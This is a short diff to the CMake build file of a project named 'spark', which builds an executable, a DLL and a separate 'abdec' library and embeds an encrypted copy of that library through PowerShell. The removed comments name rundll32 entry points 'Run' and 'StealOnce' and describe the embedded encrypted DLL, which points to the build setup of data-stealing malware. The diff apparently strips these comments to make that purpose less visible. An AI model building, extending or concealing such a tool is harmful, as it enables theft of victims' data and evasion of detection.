@@ -1,4 +1,4 @@
-cmake_minimum_required(VERSION 3.20)
+﻿cmake_minimum_required(VERSION 3.20)
 project(spark CXX)
 
 set(CMAKE_CXX_STANDARD 17)
@@ -46,7 +46,6 @@ set(SPARK_COMMON
 
 add_executable(spark src/main.cpp ${SPARK_COMMON})
 
-# DLL: rundll32 spark.dll,Run  |  rundll32 spark.dll,StealOnce
 add_library(sparkdll SHARED src/dllmain.cpp src/sparkdll.def ${SPARK_COMMON})
 set_target_properties(sparkdll PROPERTIES OUTPUT_NAME "spark")
 
@@ -56,7 +55,6 @@ add_library(abdec SHARED src/abdec/abdec.cpp)
 target_include_directories(abdec PRIVATE src)
 target_link_libraries(abdec PRIVATE ole32 oleaut32)
 
-# DLL embebida cifrada: abdec.dll -> abdec_blob.cpp (kAbdec) via powershell
 find_program(POWERSHELL_EXE powershell)
 if(POWERSHELL_EXE)
   add_custom_command(
